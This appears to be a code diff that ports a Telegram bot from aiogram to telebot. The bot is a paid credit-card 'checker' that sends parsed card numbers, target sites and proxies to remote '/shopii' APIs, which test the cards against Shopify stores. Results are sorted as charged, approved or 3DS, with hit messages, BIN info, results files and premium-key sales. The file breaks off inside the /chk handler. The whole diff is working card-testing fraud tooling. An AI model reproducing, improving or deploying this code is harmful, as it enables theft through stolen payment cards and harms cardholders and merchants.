-async def call_shopify(cc: str, site: str, proxy: str = "", stop: threading.Event = None) -> dict:
-    try:
-        attempts = 3
-        for attempt in range(attempts):
-            if stop and stop.is_set():
-                return {"Response":"STOPPED","Status":"false"}
-            api = _next_api()
-            if not api: return {"Response":"NO_API","Status":"false"}
-            payload = {"cc":cc,"site":site}
-            if proxy: payload["proxy"] = proxy
-            try:
-                async with aiohttp.ClientSession() as s:
-                    async with s.post(api.rstrip("/")+"/shopii", json=payload,
-                                      timeout=aiohttp.ClientTimeout(total=API_TIMEOUT)) as r:
-                        try:
-                            data = await r.json(content_type=None)
-                        except Exception:
-                            data = {"Response": f"HTTP_{r.status}", "Status": "false"}
-                        kind = classify(data)
-                        if kind == "error":
-                            _mark_api(api, False)
-                            if attempt < attempts - 1: continue
-                        else:
-                            _mark_api(api, True)
-                        return data
-            except asyncio.TimeoutError:
-                _mark_api(api, False)
-                if attempt < attempts - 1: continue
-                return {"Response":"NET_TIMEOUT","Status":"false"}
-            except Exception:
-                _mark_api(api, False)
-                if attempt < attempts - 1: continue
-                return {"Response":"NET_ERROR","Status":"false"}
-        return {"Response":"FAILED","Status":"false"}
-    except Exception as e:
-        log.warning(f"call_shopify crash: {e}")
-        return {"Response":"FAILED","Status":"false"}
+# ── api calls ────────────────────────────────────────────────────────────────
+async def call_shopify(cc, site, proxy="", stop=None):
+    for attempt in range(3):
+        if stop and stop.is_set(): return {"Response":"STOPPED","Status":"false"}
+        api = _next_api()
+        if not api: return {"Response":"NO_API","Status":"false"}
+        payload = {"cc":cc,"site":site}
+        if proxy: payload["proxy"] = proxy
+        try:
+            async with aiohttp.ClientSession() as s:
+                async with s.post(api.rstrip("/")+"/shopii", json=payload,
+                                  timeout=aiohttp.ClientTimeout(total=API_TIMEOUT)) as r:
+                    try: d = await r.json(content_type=None)
+                    except Exception: d = {"Response":f"HTTP_{r.status}","Status":"false"}
+                    k = classify(d)
+                    if k == "error":
+                        _api_alive[api] = False
+                        _api_fails[api] = _api_fails.get(api,0)+1
+                        _refresh_api()
+                        if attempt < 2: continue
+                    else:
+                        _api_alive[api] = True
+                        _api_fails[api] = 0
+                    return d
+        except Exception:
+            _api_alive[api] = False
+            _api_fails[api] = _api_fails.get(api,0)+1
+            _refresh_api()
+            if attempt < 2: continue
+            return {"Response":"NET_ERROR","Status":"false"}
+    return {"Response":"FAILED","Status":"false"}
 
-def classify(r: dict) -> str:
-    try:
-        resp = r.get("Response",""); st = r.get("Status","false")
-        if st=="true" or resp in ("ORDER_PAID","CHARGED","PAYMENT_SUCCESSFUL"): return "charged"
-        if resp in ("APPROVED","INSUFFICIENT_FUNDS"): return "approved"
-        if resp in ("3DS_REQUIRED","THREE_D_SECURE","AUTHENTICATION_REQUIRED"): return "threeds"
-        if resp == "STOPPED": return "error"
-        if any(x in resp for x in ("ERROR","TIMEOUT","NET_","PARSE","FAILED","NO_API","NO_PRODUCTS","HTTP_")): return "error"
-        return "declined"
-    except Exception:
-        return "error"
+def classify(r):
+    resp = r.get("Response",""); st = r.get("Status","false")
+    if st == "true" or resp in ("ORDER_PAID","CHARGED","PAYMENT_SUCCESSFUL"): return "charged"
+    if resp in ("APPROVED","INSUFFICIENT_FUNDS"): return "approved"
+    if resp in ("3DS_REQUIRED","THREE_D_SECURE","AUTHENTICATION_REQUIRED"): return "threeds"
+    if any(x in resp for x in ("ERROR","TIMEOUT","NET_","FAILED","NO_API","NO_PRODUCTS","HTTP_","STOPPED")): return "error"
+    return "declined"
 
-# ══════════════════════════════════════════════════════════════════════════════
-# CARD PARSER
-# ══════════════════════════════════════════════════════════════════════════════
-def parse_card(text: str) -> Optional[str]:
-    try:
-        parts = re.split(r"[|\s:/]+", text.strip())
-        if len(parts) < 4 or not (13 <= len(parts[0]) <= 19 and parts[0].isdigit()): return None
-        return f"{parts[0]}|{parts[1]}|{parts[2]}|{parts[3]}"
-    except Exception: return None
+# ── card parser ──────────────────────────────────────────────────────────────
+def parse_card(t):
+    parts = re.split(r"[|\s:/]+", (t or "").strip())
+    if len(parts) < 4 or not (13 <= len(parts[0]) <= 19 and parts[0].isdigit()): return None
+    return f"{parts[0]}|{parts[1]}|{parts[2]}|{parts[3]}"
 
-def parse_cards(text: str) -> list:
-    try:
-        return [c for c in (parse_card(l.strip()) for l in text.splitlines()) if c]
-    except Exception: return []
+def parse_cards(t):
+    return [c for c in (parse_card(l.strip()) for l in (t or "").splitlines()) if c]
 
-# ══════════════════════════════════════════════════════════════════════════════
-# MESSAGE BUILDERS
-# ══════════════════════════════════════════════════════════════════════════════
-def _resp_icon(kind: str) -> str:
-    return {"charged":"💎","approved":"✅","threeds":"🟡","declined":"❌","error":"🔴"}.get(kind,"⚪")
-
-def _fmt_price(price, currency) -> str:
-    try:
-        if price is None or price == "": return ""
-        return f"{float(price):.2f} {currency or ''}".strip()
-    except (ValueError, TypeError):
-        try: return f"{price} {currency or ''}".strip()
-        except Exception: return ""
+# ── builders ─────────────────────────────────────────────────────────────────
+def _fmt_price(p, c):
+    if p in (None, ""): return ""
+    try: return f"{float(p):.2f} {c or ''}".strip()
+    except (ValueError, TypeError): return f"{p} {c or ''}".strip()
 
 def build_dashboard(uname, uid, total, done, s, last_cc, last_resp, last_site,
-                    gate="SHOPIFY", last_price=None, last_currency=""):
-    try:
-        pct  = f"{(done/total*100):.1f}" if total else "0.0"
-        elap = ist_elapsed(s["start_ts"] if s else 0)
-        site_short = last_site.replace("https://","").replace("http://","")[:36] if last_site else "—"
-        status = "✅ Dᴏɴᴇ" if done >= total else "🔄 Cʜᴇᴄᴋɪɴɢ..."
-        price_line = _fmt_price(last_price, last_currency)
-        approved = s["approved"] if s else 0
-        charged  = s["charged"] if s else 0
-        threeds  = s["threeds"] if s else 0
-        dead     = s["dead"] if s else 0
-        errors   = s["errors"] if s else 0
-        body = (
-            f"◈ Gᴀᴛᴇ    ▸ <code>{gate}</code>\n"
-            f"◈ Sᴛᴀᴛᴜꜱ  ▸ {status}\n{D2}\n"
-            f"◈ Pʀᴏɢʀᴇꜱꜱ ▸ {pct}% | {done}/{total}\n"
-            f"◈ Sɪᴛᴇ    ▸ <code>{site_short}</code>\n"
-            f"◈ Pʀɪᴄᴇ   ▸ <b>{price_line or '—'}</b>\n"
-            f"◈ Cᴄ      ▸ <code>{last_cc}</code>\n"
-            f"◈ Rᴇꜱ     ▸ {last_resp}\n{D2}\n"
-            f"✅ Aᴘᴘʀᴏᴠᴇᴅ ▸ {approved}\n"
-            f"💎 Cʜᴀʀɢᴇᴅ  ▸ {charged}\n"
-            f"🟡 3Dꜱ      ▸ {threeds}\n"
-            f"❌ Dᴇᴀᴅ     ▸ {dead}\n"
-            f"⚠️ Eʀʀᴏʀꜱ   ▸ {errors}\n{D2}\n"
-            f"⏱ Tɪᴍᴇ    ▸ {ist_now()} ({elap})"
-        )
-        footer = f"👤 @{uname}  [{db_plan_label(uid)}]  •  🤖 {BOT_NAME}"
-        return panel(f"CC Cʜᴇᴄᴋᴇʀ — {gate}", body, footer)
-    except Exception as e:
-        log.warning(f"build_dashboard: {e}")
-        return panel("CC Cʜᴇᴄᴋᴇʀ", f"◈ {done}/{total}")
+                    last_price=None, last_currency=""):
+    pct  = f"{(done/total*100):.1f}" if total else "0.0"
+    elap = ist_elapsed(s["start_ts"] if s else 0)
+    site_short = (last_site or "—").replace("https://","").replace("http://","")[:36]
+    status = "✅ Dᴏɴᴇ" if done >= total else "🔄 Cʜᴇᴄᴋɪɴɢ..."
+    price_line = _fmt_price(last_price, last_currency) or "—"
+    body = (
+        f"◈ Sᴛᴀᴛᴜꜱ  ▸ {status}\n{D2}\n"
+        f"◈ Pʀᴏɢʀᴇꜱꜱ ▸ {pct}% | {done}/{total}\n"
+        f"◈ Sɪᴛᴇ    ▸ <code>{site_short}</code>\n"
+        f"◈ Pʀɪᴄᴇ   ▸ <b>{price_line}</b>\n"
+        f"◈ Cᴄ      ▸ <code>{last_cc}</code>\n"
+        f"◈ Rᴇꜱ     ▸ {last_resp}\n{D2}\n"
+        f"✅ Aᴘᴘʀᴏᴠᴇᴅ ▸ {s['approved'] if s else 0}\n"
+        f"💎 Cʜᴀʀɢᴇᴅ  ▸ {s['charged'] if s else 0}\n"
+        f"🟡 3Dꜱ      ▸ {s['threeds'] if s else 0}\n"
+        f"❌ Dᴇᴀᴅ     ▸ {s['dead'] if s else 0}\n"
+        f"⚠️ Eʀʀᴏʀꜱ   ▸ {s['errors'] if s else 0}\n{D2}\n"
+        f"⏱ Tɪᴍᴇ    ▸ {ist_now()} ({elap})"
+    )
+    return panel("CC Cʜᴇᴄᴋᴇʀ — SHOPIFY", body,
+                 f"👤 @{uname}  [{db_plan_label(uid)}]  •  🤖 {BOT_NAME}")
 
-def build_hit(uname, uid, cc, result, kind, bin_info, gate="Shopify"):
-    try:
-        icon  = _resp_icon(kind)
-        label = {"charged":"Cʜᴀʀɢᴇᴅ 💎","approved":"Aᴘᴘʀᴏᴠᴇᴅ ✅","threeds":"3Dꜱ Rᴇǫᴜɪʀᴇᴅ 🟡"}.get(kind,"Lɪᴠᴇ ✅")
-        resp  = result.get("Response","?")
-        price = result.get("Price", "") or ""
-        curr  = result.get("Currency", "") or ""
-        gate_line = f"{gate} ▸ {price} {curr}".strip() if price else gate
-        body = (f"💳 <code>{cc}</code>\n{D2}\n"
-                f"◈ Gᴀᴛᴇ  ▸ {gate_line}\n"
-                f"◈ Rᴇꜱᴘ  ▸ <b>{resp}</b>\n"
-                f"◈ Bɪɴ   ▸ {bin_info}\n{D2}\n"
-                f"⏱ {ist_now()}")
-        footer = f"👤 @{uname} [{db_plan_label(uid)}]  •  🤖 {BOT_NAME}"
-        return panel(f"{icon} {label}", body, footer)
-    except Exception:
-        return f"<code>{cc}</code> — {kind}"
+def build_hit(uname, uid, cc, res, kind, bin_info):
+    icon  = {"charged":"💎","approved":"✅","threeds":"🟡"}.get(kind,"⚪")
+    label = {"charged":"Cʜᴀʀɢᴇᴅ 💎","approved":"Aᴘᴘʀᴏᴠᴇᴅ ✅","threeds":"3Dꜱ Rᴇǫ 🟡"}.get(kind,"Lɪᴠᴇ ✅")
+    resp  = res.get("Response","?")
+    price = res.get("Price","") or ""; curr = res.get("Currency","") or ""
+    gl    = f"{res.get('Gateway','Shopify')} ▸ {price} {curr}".strip() if price else res.get('Gateway','Shopify')
+    body = (f"💳 <code>{cc}</code>\n{D2}\n"
+            f"◈ Gᴀᴛᴇ  ▸ {gl}\n◈ Rᴇꜱᴘ  ▸ <b>{resp}</b>\n"
+            f"◈ Bɪɴ   ▸ {bin_info}\n{D2}\n⏱ {ist_now()}")
+    return panel(f"{icon} {label}", body,
+                 f"👤 @{uname} [{db_plan_label(uid)}] • 🤖 {BOT_NAME}")
 
-def build_results_file(uname, uid, total, start_ts, charged, approved, threeds, dead, err, gate="Shopify") -> str:
-    try:
-        sep  = "═"*55; dash = "─"*55
-        lines = [sep, f"  {BOT_NAME} — {gate.upper()} RESULTS", sep,
-                 f"Date    : {datetime.now(IST).strftime('%Y-%m-%d %I:%M %p IST')}",
-                 f"Elapsed : {ist_elapsed(start_ts)}",
-                 f"User    : @{uname} ({uid}) [{db_plan_label(uid)}]",
-                 f"Gate    : {gate}", dash,
-                 f"Total   : {total}",
-                 f"Charged : {len(charged)}",
-                 f"Approved: {len(approved)}",
-                 f"3DS     : {len(threeds)}",
-                 f"Dead    : {len(dead)}",
-                 f"Errors  : {len(err)}", sep, ""]
-        def _sec(t, items):
-            lines.append(f"── {t} ({len(items)}) ──")
-            lines.extend(["  " + i for i in items] if items else ["  (none)"])
-            lines.append("")
-        _sec("💎 CHARGED",  charged)
-        _sec("✅ APPROVED", approved)
-        _sec("🟡 3DS",      threeds)
-        _sec("❌ DEAD",     dead)
-        _sec("⚠️ ERRORS",  err)
-        lines += [sep, f"  Generated by {BOT_NAME} • {OWNER_TG}", sep]
-        return "\n".join(lines)
-    except Exception:
-        return "results"
+def build_results(uname, uid, total, start_ts, charged, approved, threeds, dead, err):
+    sep  = "═"*55
+    lines = [sep, f"  {BOT_NAME} — RESULTS", sep,
+             f"Date    : {datetime.now(IST).strftime('%Y-%m-%d %I:%M %p IST')}",
+             f"Elapsed : {ist_elapsed(start_ts)}",
+             f"User    : @{uname} ({uid}) [{db_plan_label(uid)}]", "─"*55,
+             f"Total   : {total}",
+             f"Charged : {len(charged)}",
+             f"Approved: {len(approved)}",
+             f"3DS     : {len(threeds)}",
+             f"Dead    : {len(dead)}",
+             f"Errors  : {len(err)}", sep, ""]
+    def sec(t, items):
+        lines.append(f"── {t} ({len(items)}) ──")
+        lines.extend(["  " + i for i in items] if items else ["  (none)"])
+        lines.append("")
+    sec("💎 CHARGED",  charged)
+    sec("✅ APPROVED", approved)
+    sec("🟡 3DS",      threeds)
+    sec("❌ DEAD",     dead)
+    sec("⚠️ ERRORS",  err)
+    lines += [sep, f"  {BOT_NAME} • {OWNER_TG}", sep]
+    return "\n".join(lines)
 
-# ══════════════════════════════════════════════════════════════════════════════
-# KEYBOARDS
-# ══════════════════════════════════════════════════════════════════════════════
-def kb_main(uid: int) -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
+# ── keyboards ────────────────────────────────────────────────────────────────
+def kb_main(uid):
+    rows = []
     if uid in ADMIN_IDS:
-        b.row(btn("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", cb="adm_panel"))
-    b.row(btn("🔍 Cʜᴇᴄᴋᴇʀ", cb="menu_checker"),
-          btn("💎 Bᴜʏ Pʀᴇᴍɪᴜᴍ", cb="menu_buy"))
-    b.row(btn("🛠️ Tᴏᴏʟꜱ", cb="menu_tools"),
-          btn("📊 Sᴛᴀᴛꜱ", cb="menu_stats"))
-    b.row(btn("📢 Cʜᴀɴɴᴇʟ", url=f"https://t.me/{OWNER_CHAN.lstrip('@')}"),
-          btn("🆘 Sᴜᴘᴘᴏʀᴛ", url=f"https://t.me/{OWNER_TG.lstrip('@')}"))
-    return b.as_markup()
+        rows.append([Btn("👑 Aᴅᴍɪɴ Pᴀɴᴇʟ", style="danger", callback_data="adm_panel")])
+    rows += [
+        [Btn("🔍 Cʜᴇᴄᴋᴇʀ", style="primary", callback_data="menu_checker"),
+         Btn("💎 Bᴜʏ Pʀᴇᴍɪᴜᴍ", style="success", callback_data="menu_buy")],
+        [Btn("🛠️ Tᴏᴏʟꜱ", style="primary", callback_data="menu_tools"),
+         Btn("📊 Sᴛᴀᴛꜱ", style="primary", callback_data="menu_stats")],
+        [Btn("📢 Cʜᴀɴɴᴇʟ", style="primary", url=f"https://t.me/{OWNER_CHAN.lstrip('@')}"),
+         Btn("🆘 Sᴜᴘᴘᴏʀᴛ", style="primary", url=f"https://t.me/{OWNER_TG.lstrip('@')}")],
+    ]
+    return types.InlineKeyboardMarkup(rows)
 
-def kb_checker() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("🛒 Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ", cb="gate_shopify"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_main"))
-    return b.as_markup()
+def kb_checker():
+    return types.InlineKeyboardMarkup([
+        [Btn("🛒 Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ", style="success", callback_data="gate_shopify")],
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_main")],
+    ])
 
-def kb_site_mode() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("🤖 Bᴏᴛ Sɪᴛᴇꜱ", cb="site_bot"),
-          btn("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ", cb="site_custom"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="menu_checker"))
-    return b.as_markup()
+def kb_site():
+    return types.InlineKeyboardMarkup([
+        [Btn("🤖 Bᴏᴛ Sɪᴛᴇꜱ", callback_data="site_bot"),
+         Btn("🔗 Cᴜꜱᴛᴏᴍ Sɪᴛᴇ", callback_data="site_custom")],
+        [Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="menu_checker")],
+    ])
 
-def kb_proxy_mode() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("✅ Wɪᴛʜ Pʀᴏxʏ", cb="pxy_yes"),
-          btn("🚫 Nᴏ Pʀᴏxʏ", cb="pxy_no"))
-    b.row(btn("🔙 Bᴀᴄᴋ", cb="site_mode_back"))
-    return b.as_markup()
+def kb_proxy():
+    b = [[Btn("✅ Wɪᴛʜ Pʀᴏxʏ", style="success", callback_data="pxy_yes")]]
+    if _read_lines(F_PROXY):
+        b[0].append(Btn("🚫 Nᴏ Pʀᴏxʏ", style="danger", callback_data="pxy_no"))
+    else:
+        b[0] = [Btn("🚫 Nᴏ Pʀᴏxʏ", style="danger", callback_data="pxy_no")]
+    b.append([Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data="site_mode_back")])
+    return types.InlineKeyboardMarkup(b)
 
-def kb_stop(uid: int) -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("⛔ Sᴛᴏᴘ Cʜᴇᴄᴋɪɴɢ", cb=f"stop_{uid}"))
-    return b.as_markup()
+def kb_stop(uid):
+    return types.InlineKeyboardMarkup([
+        [Btn("⛔ Sᴛᴏᴘ Cʜᴇᴄᴋɪɴɢ", style="danger", callback_data=f"stop_{uid}")]
+    ])
 
-def kb_done() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("✅ Cᴏᴍᴘʟᴇᴛᴇᴅ", cb="noop"),
-          btn("🏠 Mᴇɴᴜ", cb="menu_main"))
-    return b.as_markup()
+def kb_done():
+    return types.InlineKeyboardMarkup([
+        [Btn("✅ Cᴏᴍᴘʟᴇᴛᴇᴅ", style="success", callback_data="noop"),
+         Btn("🏠 Mᴇɴᴜ", style="primary", callback_data="menu_main")]
+    ])
 
-def kb_admin() -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("👥 Uꜱᴇʀꜱ", cb="adm_users"),
-          btn("🔑 Kᴇʏꜱ", cb="adm_keys"))
-    b.row(btn("🌐 Pʀᴏxɪᴇꜱ", cb="adm_proxies"),
-          btn("🔗 Sɪᴛᴇꜱ", cb="adm_sites"))
-    b.row(btn("📡 Aᴘɪꜱ", cb="adm_apis"))
-    b.row(btn("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ", cb="adm_bc"))
-    b.row(btn("🩺 API Hᴇᴀʟᴛʜ", cb="adm_health"),
-          btn("🔄 Sᴡᴇᴇᴘ Pʀᴏxɪᴇꜱ", cb="adm_sweep"))
-    b.row(btn("🏠 Mᴇɴᴜ", cb="menu_main"))
-    return b.as_markup()
+def kb_admin():
+    return types.InlineKeyboardMarkup([
+        [Btn("👥 Uꜱᴇʀꜱ", callback_data="adm_users"),
+         Btn("🔑 Kᴇʏꜱ", callback_data="adm_keys")],
+        [Btn("🌐 Pʀᴏxɪᴇꜱ", callback_data="adm_proxies"),
+         Btn("🔗 Sɪᴛᴇꜱ", callback_data="adm_sites")],
+        [Btn("📡 Aᴘɪꜱ", callback_data="adm_apis"),
+         Btn("📢 Bʀᴏᴀᴅᴄᴀꜱᴛ", callback_data="adm_bc")],
+        [Btn("🏠 Mᴇɴᴜ", style="danger", callback_data="menu_main")],
+    ])
 
-def kb_back(target="menu_main") -> InlineKeyboardMarkup:
-    b = InlineKeyboardBuilder()
-    b.row(btn("🔙 Bᴀᴄᴋ", cb=target))
-    return b.as_markup()
+def kb_back(t="menu_main"):
+    return types.InlineKeyboardMarkup([[Btn("🔙 Bᴀᴄᴋ", style="danger", callback_data=t)]])
 
-# ══════════════════════════════════════════════════════════════════════════════
-# BOT
-# ══════════════════════════════════════════════════════════════════════════════
-bot = Bot(token=BOT_TOKEN, default=DefaultBotProperties(parse_mode=ParseMode.HTML))
-dp  = Dispatcher(storage=MemoryStorage())
-router = Router()
-dp.include_router(router)
+# ── bot ──────────────────────────────────────────────────────────────────────
+bot = telebot.TeleBot(BOT_TOKEN, parse_mode="HTML", threaded=True)
 
-class St(StatesGroup):
-    awaiting_site = State()
+def guard_premium(m):
+    uid = m.from_user.id
+    db_upsert_user(uid, m.from_user.username)
+    if db_is_premium(uid): return True
+    bot.reply_to(m, panel("🔒 Pʀᴇᴍɪᴜᴍ Rᴇǫᴜɪʀᴇᴅ",
+        f"◈ /redeem KEY\n◈ Bᴜʏ ᴀᴛ {OWNER_TG}", f"🤖 {BOT_NAME}"))
+    return False
 
-def guard_premium_msg(msg: Message) -> bool:
+def guard_admin(m):
+    if m.from_user.id in ADMIN_IDS: return True
+    bot.reply_to(m, "🚫 <b>Aᴅᴍɪɴ Oɴʟʏ.</b>")
+    return False
+
+# ── /start ───────────────────────────────────────────────────────────────────
+@bot.message_handler(commands=["start","help"])
+def cmd_start(m):
     try:
-        uid = msg.from_user.id
-        db_upsert_user(uid, msg.from_user.username)
-        if db_is_premium(uid): return True
-        asyncio.create_task(msg.reply(panel("🔒 Pʀᴇᴍɪᴜᴍ Rᴇǫᴜɪʀᴇᴅ",
-            "◈ Rᴇᴅᴇᴇᴍ ᴀ ᴋᴇʏ ᴡɪᴛʜ /redeem KEY\n◈ Bᴜʏ ᴀᴛ " + OWNER_TG,
-            f"🤖 {BOT_NAME}")))
-        return False
-    except Exception:
-        return False
-
-def guard_admin_msg(msg: Message) -> bool:
-    try:
-        if msg.from_user.id in ADMIN_IDS: return True
-        asyncio.create_task(msg.reply("🚫 <b>Aᴅᴍɪɴ Oɴʟʏ.</b>"))
-        return False
-    except Exception: return False
-
-# ══════════════════════════════════════════════════════════════════════════════
-# /start  /help
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(CommandStart())
-@router.message(Command("help"))
-async def cmd_start(msg: Message, state: FSMContext):
-    try:
-        uid = msg.from_user.id
-        uname = msg.from_user.username or str(uid)
+        uid   = m.from_user.id
+        uname = m.from_user.username or str(uid)
         is_new = db_get_user(uid) is None
         db_upsert_user(uid, uname)
-        try: await state.clear()
-        except Exception: pass
 
-        welcome_line = ""
+        wline = ""
         if is_new:
-            k = db_gen_public_key(uid)
+            k = db_gen_welcome_key(uid)
             if k:
                 row, st = db_redeem_key(k, uid)
                 if st == "ok":
                     db_set_plan(uid, row["plan"], row["days"])
-                    welcome_line = f"🎁 Wᴇʟᴄᴏᴍᴇ Kᴇʏ ▸ <code>{k}</code> (1 ᴅᴀʏ ✓ ᴀᴜᴛᴏ-ʀᴇᴅᴇᴇᴍᴇᴅ)\n{D2}\n"
+                    wline = f"🎁 Wᴇʟᴄᴏᴍᴇ Kᴇʏ ▸ <code>{k}</code>\n{D2}\n"
 
-        body = (
-            f"◈ Uꜱᴇʀ   ▸ @{uname}\n"
-            f"◈ ɪᴅ     ▸ <code>{uid}</code>\n"
-            f"◈ Pʟᴀɴ   ▸ {db_plan_label(uid)}\n{D2}\n"
-            f"{welcome_line}"
-            f"◈ /chk  ▸ Sʜᴏᴘɪꜰʏ Gᴀᴛᴇ\n"
-            f"◈ /bin  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n{D2}\n"
-            f"◈ Oᴡɴᴇʀ  ▸ {OWNER_TG}\n"
-            f"◈ Cʜᴀɴ   ▸ {OWNER_CHAN}"
-        )
-        await msg.answer(panel(f"⚡ Wᴇʟᴄᴏᴍᴇ ᴛᴏ {BOT_NAME}", body, "👇 Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ"),
-                         reply_markup=kb_main(uid))
+        body = (f"◈ Uꜱᴇʀ   ▸ @{uname}\n◈ Pʟᴀɴ   ▸ {db_plan_label(uid)}\n{D2}\n"
+                f"{wline}◈ /chk  ▸ Sʜᴏᴘɪꜰʏ\n◈ /bin  ▸ Bɪɴ Lᴏᴏᴋᴜᴘ\n"
+                f"◈ /mykey ▸ Rᴇᴅᴇᴇᴍᴇᴅ Kᴇʏꜱ\n{D2}\n"
+                f"◈ Oᴡɴᴇʀ ▸ {OWNER_TG}")
+        bot.send_message(m.chat.id, panel(f"⚡ Wᴇʟᴄᴏᴍᴇ ᴛᴏ {BOT_NAME}", body,
+                        "👇 Sᴇʟᴇᴄᴛ ᴀɴ ᴏᴘᴛɪᴏɴ ʙᴇʟᴏᴡ"), reply_markup=kb_main(uid))
     except Exception as e:
-        log.warning(f"cmd_start: {e}")
-        try: await msg.answer("⚠️ start error, try again.")
-        except Exception: pass
+        log.warning(f"start: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# /redeem  /mykey
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(Command("redeem"))
-async def cmd_redeem(msg: Message):
+# ── /redeem /mykey ───────────────────────────────────────────────────────────
+@bot.message_handler(commands=["redeem"])
+def cmd_redeem(m):
     try:
-        uid = msg.from_user.id
-        db_upsert_user(uid, msg.from_user.username)
-        parts = msg.text.strip().split()
-        if len(parts) < 2:
-            await msg.reply(panel("🔑 Rᴇᴅᴇᴇᴍ", "◈ Usage: /redeem KEY")); return
-        key = parts[1].strip().upper()
-        row, status = db_redeem_key(key, uid)
-        if status == "invalid":
-            await msg.reply(panel("❌ Iɴᴠᴀʟɪᴅ Kᴇʏ", f"◈ <code>{key}</code> ɴᴏᴛ ꜰᴏᴜɴᴅ.")); return
-        if status == "already_redeemed_by_you":
-            await msg.reply(panel("❌ Aʟʀᴇᴀᴅʏ Rᴇᴅᴇᴇᴍᴇᴅ",
-                "◈ Yᴏᴜ ᴀʟʀᴇᴀᴅʏ ᴜꜱᴇᴅ ᴛʜɪꜱ ᴋᴇʏ.")); return
-        if status == "used":
-            await msg.reply(panel("❌ Kᴇʏ Eхᴘɪʀᴇᴅ", "◈ Tʜɪꜱ ᴋᴇʏ ʜᴀꜱ ʙᴇᴇɴ ꜰᴜʟʟʏ ᴜꜱᴇᴅ.")); return
-        if status == "error":
-            await msg.reply(panel("❌ Eʀʀᴏʀ", "◈ Try again.")); return
+        uid = m.from_user.id
+        db_upsert_user(uid, m.from_user.username)
+        p = m.text.strip().split()
+        if len(p) < 2:
+            bot.reply_to(m, panel("🔑 Rᴇᴅᴇᴇᴍ", "◈ /redeem KEY")); return
+        key = p[1].strip().upper()
+        row, st = db_redeem_key(key, uid)
+        if st == "invalid": bot.reply_to(m, panel("❌ Iɴᴠᴀʟɪᴅ", f"<code>{key}</code> ɴᴏᴛ ꜰᴏᴜɴᴅ")); return
+        if st == "already": bot.reply_to(m, panel("❌ Aʟʀᴇᴀᴅʏ", "Yᴏᴜ ᴀʟʀᴇᴀᴅʏ ʀᴇᴅᴇᴇᴍᴇᴅ")); return
+        if st == "used":    bot.reply_to(m, panel("❌ Uꜱᴇᴅ", "Tʜɪꜱ ᴋᴇʏ ɪꜱ ᴜꜱᴇᴅ")); return
+        if st == "error":   bot.reply_to(m, panel("❌ Eʀʀᴏʀ", "Try again")); return
         db_set_plan(uid, row["plan"], row["days"])
-        await msg.reply(panel("✅ Rᴇᴅᴇᴇᴍᴇᴅ!",
-            f"◈ Pʟᴀɴ ▸ <b>{row['plan'].title()}</b>\n"
-            f"◈ Dᴀʏꜱ ▸ {row['days']}\n"
-            f"◈ Kᴇʏ  ▸ <code>{key}</code>"))
-    except Exception as e:
-        log.warning(f"cmd_redeem: {e}")
+        bot.reply_to(m, panel("✅ Rᴇᴅᴇᴇᴍᴇᴅ",
+            f"◈ Pʟᴀɴ ▸ {row['plan']}\n◈ Dᴀʏꜱ ▸ {row['days']}"))
+    except Exception as e: log.warning(f"redeem: {e}")
 
-@router.message(Command("mykey"))
-async def cmd_mykey(msg: Message):
+@bot.message_handler(commands=["mykey"])
+def cmd_mykey(m):
     try:
-        uid = msg.from_user.id
-        db_upsert_user(uid, msg.from_user.username)
+        uid = m.from_user.id
+        db_upsert_user(uid, m.from_user.username)
         with dbc() as c:
             rows = c.execute("""SELECT k.key, k.plan, k.days FROM key_redeems r
-                                JOIN keys k ON k.key = r.key WHERE r.uid=?""", (uid,)).fetchall()
-        if not rows:
-            await msg.reply(panel("🔑 Mʏ Kᴇʏꜱ", "◈ Nᴏɴᴇ ʀᴇᴅᴇᴇᴍᴇᴅ ʏᴇᴛ.")); return
-        lines = [f"◈ <code>{r['key']}</code> ▸ {r['plan']} {r['days']}d" for r in rows]
-        await msg.reply(panel(f"🔑 Mʏ Kᴇʏꜱ ({len(rows)})", "\n".join(lines)))
-    except Exception as e:
-        log.warning(f"cmd_mykey: {e}")
+                                JOIN keys k ON k.key=r.key WHERE r.uid=?""", (uid,)).fetchall()
+        if not rows: bot.reply_to(m, panel("🔑 Kᴇʏꜱ", "None ʀᴇᴅᴇᴇᴍᴇᴅ ʏᴇᴛ")); return
+        L = [f"<code>{r['key']}</code> ▸ {r['plan']} {r['days']}d" for r in rows]
+        bot.reply_to(m, panel(f"🔑 Mʏ Kᴇʏꜱ ({len(rows)})", "\n".join(L)))
+    except Exception as e: log.warning(f"mykey: {e}")
 
-# ══════════════════════════════════════════════════════════════════════════════
-# /chk — Shopify checker
-# ══════════════════════════════════════════════════════════════════════════════
-@router.message(Command("chk"))
-async def cmd_chk(msg: Message):
+# ── /chk ─────────────────────────────────────────────────────────────────────
+@bot.message_handler(commands=["chk"])
+def cmd_chk(m):
     try:
-        if not guard_premium_msg(msg): return
-        uid = msg.from_user.id
-        parts = msg.text.strip().split(maxsplit=1)
-        if len(parts) > 1:
-            card = parse_card(parts[1])
-            if card:
-                _user_cards[uid] = {"cards":[card], "gate":"shopify"}
-                await msg.reply(panel("🛒 Sɪᴛᴇ Mᴏᴅᴇ", "◈ Cʜᴏᴏꜱᴇ ꜱɪᴛᴇ ꜱᴏᴜʀᴄᴇ:"),
-                                reply_markup=kb_site_mode())
